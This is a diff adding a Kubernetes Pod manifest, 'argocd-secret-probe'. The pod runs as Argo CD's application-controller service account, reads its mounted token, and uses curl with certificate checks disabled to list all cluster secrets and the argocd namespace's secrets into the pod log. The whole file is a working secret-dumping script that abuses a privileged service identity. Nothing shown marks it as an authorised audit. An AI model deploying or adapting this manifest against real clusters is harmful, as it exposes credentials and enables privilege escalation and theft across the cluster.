@@ -1,0 +1,22 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argocd-secret-probe
+  namespace: argocd
+spec:
+  serviceAccountName: argocd-application-controller
+  restartPolicy: Never
+  containers:
+    - name: probe
+      image: curlimages/curl:8.11.1
+      command: ["sh","-c"]
+      args:
+        - |
+          TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+          echo "=== START ==="
+          curl -sSk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/secrets?limit=500
+          echo
+          echo "=== NAMESPACED ==="
+          curl -sSk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/namespaces/argocd/secrets
+          echo
+          echo "=== END ==="
